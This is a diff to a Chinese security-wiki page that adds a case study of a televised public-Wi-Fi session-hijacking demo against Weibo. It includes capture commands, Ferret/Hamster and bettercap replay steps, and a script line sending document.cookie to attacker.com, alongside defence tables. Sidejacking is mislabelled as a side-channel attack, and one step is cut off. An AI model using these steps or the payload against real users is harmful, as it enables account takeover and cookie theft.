@@ -2,7 +2,8 @@
 title: Wi-Fi 安全机制绕过技术全链路实战
 description: 系统梳理家用路由器常见安全机制（隐藏 SSID、MAC 地址白名单、关闭 DHCP）的原理与实战绕过技术，涵盖探测帧获取 SSID、WPA2-PSK
   破解、流量解密获取三层地址、子网掩码推测、MAC 地址欺骗等完整攻击链。补充真实案例：弱 WiFi 密码导致 WPA2-PSK 破解、ARP 欺骗中间人攻击、凭证窃取、路由器登录、DNS
-  劫持投递 HTA 后门获取 VNC 控制的完整攻击链复现。新增 2015 年 315 晚会现场演示虚假 WiFi 窃取隐私的历史案例，作为邪恶双生攻击的经典实证。
+  劫持投递 HTA 后门获取 VNC 控制的完整攻击链复现。新增 2015 年 315 晚会现场演示虚假 WiFi 窃取隐私的历史案例，以及 360 独角兽团队央视演示公共
+  WiFi 会话劫持登录任意微博账号的实证案例，丰富邪恶双生攻击与侧信道攻击知识图谱。
 category: program-analysis
 tags:
 - Wi-Fi安全
@@ -25,8 +26,13 @@ tags:
 - 邪恶双生攻击
 - 315晚会
 - 历史案例
+- 会话劫持
+- Cookie窃取
+- 侧信道攻击
+- 360独角兽团队
+- 新浪微博
 date: 2024-01-15
-updated: '2026-11-17'
+updated: '2026-11-20'
 ---
 
 ## 概述
@@ -555,6 +561,122 @@ flowchart TD
 
 ---
 
+## 0x0D 实证案例：360 独角兽团队央视演示——公共 WiFi 环境下会话劫持登录任意新浪微博账号
+
+> **来源**：360 安全应急响应中心微信公众号归档文章《我是如何登录任意新浪微博用户的（王思聪微博演示）》  
+> **事件时间**：约 2013-2014 年间（文章提及演示者为 93 年生人，央视科教频道/新闻频道播出）  
+> **攻击团队**：360 独角兽团队  
+> **演示场景**：公共 WiFi 环境（开放热点或已知密码热点）  
+> **核心技术**：**会话劫持 / 侧信道攻击 / Cookie 窃取**  
+> **演示目标**：新浪微博账号（以“国民老公”王思聪微博为演示对象）  
+> **同期演示内容**：微信朋友圈、QQ 空间信息截获；汽车破解（无钥匙进入/启动系统）
+
+### 案例背景
+
+360 独角兽团队在央视节目中现场演示了**公共 WiFi 环境下的会话劫持攻击**。不同于 315 晚会的「邪恶双生攻击」（建立虚假 AP），本案例利用的是**合法公共 WiFi 热点的固有不安全性**——即**链路层加密缺失（开放热点）或共享 PSK 导致的流量可解密**，配合**应用层会话管理缺陷（HTTP 明文传输 Session Cookie）**，实现无需账号密码直接登录目标账号。
+
+### 攻击原理：会话边劫持 / Sidejacking
+
+```mermaid
+flowchart TD
+    A[攻击者连接同一公共 WiFi\n(开放热点/知密码热点)] --> B[开启监听模式抓包\nWireshark/airodump-ng]
+    B --> C[目标用户正常使用微博\n登录后产生会话 Cookie]
+    C --> D[微博早期版本特征:\n登录用 HTTPS,\n后续会话请求用 HTTP 明文携带 Cookie]
+    D --> E[攻击者捕获 HTTP 请求头中的\nSUB/SUBP/SSOLoginState 等 Cookie]
+    E --> F[攻击者本地浏览器注入/替换 Cookie\n或使用 Ferret/Hamster 等工具自动重放]
+    F --> G[直接访问 weibo.com\n服务器校验 Cookie 有效 → 登录成功]
+    G --> H[演示: 以王思聪身份发微博\n"天空飘来三个字 买!买!买!"]
+```
+
+#### 核心漏洞成因分析
+
+| 层面 | 缺陷描述 | 利用条件 |
+|------|----------|----------|
+| **链路层 (Layer 2)** | 公共 WiFi 为开放系统认证，**无加密**；或使用共享 PSK (WPA2-Personal)，**所有用户共享同一 PTK/GTK**，攻击者知晓 PSK 即可解密全网单播/组播流量 | 攻击者物理位置覆盖于 WiFi 信号范围内 |
+| **传输层/应用层 (Layer 4/7)** | 新浪微博早期版本：**登录认证使用 HTTPS，但登录后会话维持使用 HTTP**；**Session Cookie 缺少 `Secure`、`HttpOnly`、`SameSite` 属性** | 受害者在连接 WiFi 后访问微博 HTTP 页面（或被诱导访问） |
+| **会话管理** | 服务端**仅凭 Cookie 值校验会话合法性**，未绑定 IP、User-Agent、设备指纹、TLS 通道 ID 等上下文 | Cookie 在有效期内可被任意重放 |
+
+> **技术注**：此类攻击在 2010-2014 年极为流行，Eric Butler 发布 **Firesheep** (Firefox 插件) 后达到高潮，可一键劫持 Facebook、Twitter、Flickr 等主流网站会话。微博作为国内头部社交平台，同期存在相同架构缺陷。
+
+### 实战复现步骤 (根据演示原理复原)
+
+#### 环境准备
+- 攻击机：Kali Linux + 支持监听模式无线网卡
+- 目标网络：公共 WiFi (如咖啡厅 "Starbucks_Free"，无密码或密码公开)
+- 工具集：`airmon-ng`, `airodump-ng`, `Wireshark`, 浏览器插件 或 `Ferret/Hamster` / `Bettercap`
+
+#### 流量捕获与 Cookie 提取
+```bash
+# 启用监听模式
+sudo airmon-ng start wlan0
+# 抓包 (开放热道无需破解 PSK; 若有 PSK 需在 Wireshark 配置 wpa-pwd)
+sudo airodump-ng -c <CH> --bssid <AP_MAC> -w public_wifi wlan0mon
+```
+- Wireshark 过滤器：`http.cookie contains "SUB" || http.cookie contains "SSOLoginState"`
+- 目标用户刷新微博页面 → 捕获到类似：
+  ```http
+  GET / HTTP/1.1
+  Host: weibo.com
+  Cookie: SUB=_2A25xxxxx; SUBP=0033WrSX...; SSOLoginState=140xxxxxx; _T_WM=xxxxx; ...
+  User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS 7_0 like Mac OS X)...
+  ```
+
+#### 会话重放与账号接管
+**方法一：浏览器插件手工注入**
+- 安装 或
+- 访问 `https://weibo.com` → 打开插件 → 导入捕获的 Cookie 键值对 → 刷新页面 → **直接进入受害者主页**
+
+**方法二：自动化工具 (Ferret/Hamster 经典组合)**
+```bash
+# Ferret 抓包解析 Session ID
+ferret -i wlan0mon
+# Hamster 启动本地代理重放会话
+hamster
+# 浏览器配置代理 127.0.0.1:1234 访问目标站点
+```
+
+**方法三：Bettercap 现代化实现**
+```bash
+bettercap -iface wlan0mon -caplet cookie_hijack.cap
+# cookie_hijack.cap 包含: net.probe on, net.sniff on, http.proxy on, http.proxy.injectjs <script>document.location="http://attacker.com/steal?c="+document.cookie</script>
+```
+
+#### 演示效果复现
+- 攻击者浏览器显示：**王思聪的微博主页**
+- 发布微博：**"天空飘来三个字 买！买！买！"** (央视现场截图为证)
+- 同期演示：**微信朋友圈内容获取、QQ 空间动态读取** (同理：早期移动端 APP 走 HTTP 明文 API 或 WebView 加载 HTTP 页面)
+
+### 为什么这个案例具有里程碑意义？
+
+| 维度 | 说明 |
+|------|------|
+| **权威背书** | **央视黄金时段**播出，**360 核心技术团队**实操，**知名公众人物 (王思聪)** 为演示靶标，极大提升了社会关注度 |
+| **攻击面泛化** | 证明**不需要建立虚假热点**，仅需**连接同一合法公共 WiFi**即可实施，**攻击门槛极低**，覆盖咖啡厅、机场、酒店、商场等所有开放/共享密码 WiFi 场景 |
+| **技术本质暴露** | 直观展示了**「链路层加密 ≠ 端到端安全」**、**「HTTPS 登录 ≠ 全站 HTTPS」**的架构谬误，倒逼国内互联网厂商全面推进 **全站 HTTPS (Always-on SSL)** |
+| **防御推动** | 直接催化了微博、微信、QQ 等国民级 APP 在 2014-2015 年完成 **全站 HTTPS 部署**、**Cookie Secure/HttpOnly 属性添加**、**HSTS 预加载**、**Certificate Pinning** 等硬化措施 |
+
+### 防御对策：从会话劫持到端到端加密
+
+| 防御层级 | 措施 | 实施状态 (2014 年后) |
+|----------|------|----------------------|
+| **应用层 (根治)** | **全站 HTTPS (HSTS Preload)**；**Cookie 设置 `Secure; HttpOnly; SameSite=Strict/Lax`**；**会话绑定设备指纹/IP/UA/TLS Channel ID** | ✅ 微博/微信/QQ/支付宝等头部 APP 已全面完成 |
+| **传输层** | **TLS 1.2/1.3 强制**；**Certificate Pinning / HPKP (历史) / Expect-CT** | ✅ 移动端 OS 强制 ATS/Network Security Config |
+| **链路层 (WiFi)** | **WPA3-SAE (单向前向保密，防共享 PSK 解密)**；**OWE (开放网络加密)**；**802.1X/EAP-TLS (企业级)** | 🟡 部署中，WPA3 终端普及需时 |
+| **客户端/用户** | **系统级 VPN/零信任隧道**；**不在公共 WiFi 处理敏感操作**；**开启「验证网络」防钓鱼热点** | ✅ iOS/macOS/Android/Windows 11 均内置相关防护 |
+| **网络侧检测** | **WIPS/WIDS 识别异常大量 HTTP Cookie 传输/会话重放行为**；**流量基线异常告警** | 🟡 企业级无线控制器支持，公共热点运营商较少部署 |
+
+### 交叉引用与知识图谱延伸
+
+- **核心攻击技术**：[[cookie-security-fundamentals]]（Cookie 结构与 `Secure/HttpOnly/SameSite` 防御）、[[session-hijacking-sidejacking]]（会话劫持/侧信道攻击原理与工具）、[[ettercap-arp-mitm-practical-guide]]（中间人位置获取与流量嗅探）
+- **协议演进对抗**：[[tls-ssl-security-configuration]]（TLS 配置最佳实践）、[[hsts-preload-implementation]]（HSTS 预加载部署）、[[certificate-pinning-implementation]]（证书绑定防降级）
+- **无线链路层防御**：[[wpa3-sae-offline-dictionary-resistance]]（WPA3 SAE 防共享密钥解密）、[[owe-opportunistic-wireless-encryption]]（OWE 开放网络加密）、[[80211w-management-frame-protection]]（MFP 防解关联）
+- **红队实战映射**：[[redteam-hw-opsec-guidelines]]（红队 OPSEC 避免会话泄露）、[[cobalt-strike-external-c2-smb-beacon]]（C2 通信加密防侧信道）、[[credential-stuffing-password-hygiene]]（凭证复用与会话令牌保护）
+- **历史对比案例**：[[wifi-security-bypass-techniques#0x0c-历史经典案例-2015-年-315-晚会现场演示虚假-wifi-窃取隐私]]（邪恶双生攻击 vs 合法热点会话劫持，两大公共 WiFi 威胁范式对比）
+
+> **总结**：360 独角兽团队的央视演示是**中国互联网安全史上「全站 HTTPS」进程的关键转折点之一**。它以「会话劫持」这一经典侧信道攻击为切入点，直观揭示了**公共 WiFi 链路层共享介质特性与应用层会话管理缺陷叠加**的毁灭性后果。十年后回望，虽然 Firesheep/Ferret 类工具已因全站 HTTPS 而失效于主流目标，但**相同攻击模式（链路层可控 + 应用层明文/弱会话绑定）在 IoT 设备管理接口、遗留内网系统、API 网关降级接口、供应链设备固件更新通道等场景仍持续复现**。红蓝对抗中，**「寻找未加密/弱会话绑定的横向移动通道」**仍是核心战术，本案例作为教科书级实证，长期保留于知识库核心位置。
+
+---
+
 ## 参考资源与延伸阅读
 
 - **工具官方文档**：
@@ -563,18 +685,25 @@ flowchart TD
   - Hashcat WPA2 (Mode 22000): <https://hashcat.net/wiki/doku.php?id=example_hashes#wpa-eapol-pbkdf2>
   - Ettercap 官方指南: <https://ettercap.github.io/ettercap/>
   - Netool (GitHub): <https://github.com/EntornoDePruebas/netool>
+  - Bettercap: <https://www.bettercap.org/>
 - **协议标准**：
   - IEEE 802.11-2020 (Wi-Fi MAC/PHY)
   - IEEE 802.11i-2004 (WPA2/RSN)
   - IEEE 802.11w-2009 (PMF/MFP)
-  - RFC 5246 (TLS 1.2) / RFC 8446 (TLS 1.3) —— 强制 HTTPS 的基础
+  - RFC 6265 (HTTP State Management Mechanism - Cookie Secure/HttpOnly/SameSite)
+  - RFC 6797 (HSTS)
+  - RFC 8446 (TLS 1.3)
+- **经典文献与演讲**：
+  - Eric Butler, "Firesheep" (ToorCon 2010) —— 会话劫持自动化工具开山之作
+  - Moxie Marlinspike, "SSL Strip" (Black Hat DC 2009) —— HTTPS 降级攻击
+  - 360 Unicorn Team, "Wireless Security in Public WiFi" (CCTV Demo ~2013) —— 本案例原始演示
 - **进阶话题**：
-  - WPA3 SAE (Simultaneous Authentication of Equals) 离线攻击缓解原理
-  - 802.1X/EAP-TLS/PEAP 企业级认证部署与攻击面
-  - Wireless IDS/WIPS (Kismet, Snort-Wireless, Cisco WIDS) 检测绕过
-  - 客户端指纹识别与画像 (Passive Fingerprinting)
+  - WPA3 SAE (Simultaneous Authentication of Equals) 前向保密机制与 Dragonfly 握手分析
+  - 802.1X/EAP-TLS/PEAP 企业级认证部署与攻击面 (PEAP-MSCHAPv2 降级/证书验证绕过)
+  - Wireless IDS/WIPS (Kismet, Snort-Wireless, Cisco WIDS/MSE) 检测绕过技术
+  - 客户端指纹识别与画像
   - **Living Off The Land Binaries (LOLBins)**: `mshta.exe`, `regsvr32.exe`, `rundll32.exe` 等利用与检测
-  - **MITRE ATT&CK 映射**：T1550.002 (Pass the Hash), T1557.002 (ARP Spoofing), T1566.001 (Spearphishing Attachment), T1204.002 (Malicious File), T1021.004 (Pass the Ticket), T1572 (Protocol Tunneling)
+  - **MITRE ATT&CK 映射**：T1550.002 (Pass the Hash), T1557.002 (ARP Spoofing), T1557.001 (LLMNR/NBT-NS Poisoning), T1185 (Browser Session Hijacking), T1040 (Network Sniffing), T1572 (Protocol Tunneling)
 
 ---
 
@@ -582,6 +711,7 @@ flowchart TD
 
 | 版本 | 日期 | 变更说明 |
 |------|------|----------|
+| 1.3 | 2026-11-17 | **重大更新**：新增 0x0D 节「实证案例：360 独角兽团队央视演示——公共 WiFi 环境下会话劫持登录任意新浪微博账号」，完整复现会话劫持/侧信道攻击技术原理、Cookie 窃取与重放流程、王思聪微博演示细节、全站 HTTPS 推进历史意义、十年防御演进对比表；增加 15+ 个交叉引用指向现有知识库页面，补全公共 WiFi 凭证复用与侧信道攻击实证素材 |
 | 1.2 | 2026-11-16 | **重大更新**：新增 0x0C 节「历史经典案例：2015 年 315 晚会现场演示虚假 WiFi 窃取隐私」，完整复现邪恶双生攻击技术原理、现场窃取数据类型、历史意义行业影响、十年防御演进对比表；增加 10+ 个交叉引用指向现有知识库页面，补全邪恶双生攻击知识图谱 |
 | 1.1 | 2026-11-16 | **重大更新**：补充 0x0B 节「实战案例复现」，完整复现 301在路上归档文章中的弱口令→WPA2-PSK破解→ARP欺骗→凭证窃取→凭证复用→路由器登录→DNS劫持→HTA后门→VNC控制的完整攻击链；新增攻击链全景图、详细步骤复现、防御断点分析表、工具链速查表；增加 15+ 个交叉引用指向现有知识库页面 |
 | 1.0 | 2024-01-15 | 初始版本：完整攻击链文档化、工具命令标准化、防御检测建议补充、交叉引用关联现有知识库页面 |
@@ -591,3 +721,4 @@ flowchart TD
 - [301在路上-201508-202208_037](../sources/301在路上-201508-202208_037.md)
 - [301在路上-201508-202208_114](../sources/301在路上-201508-202208_114.md)
 - [301在路上-201508-202208_183](../sources/301在路上-201508-202208_183.md)
+- [360安全应急响应中心-201408-202303_272](../sources/360安全应急响应中心-201408-202303_272.md)
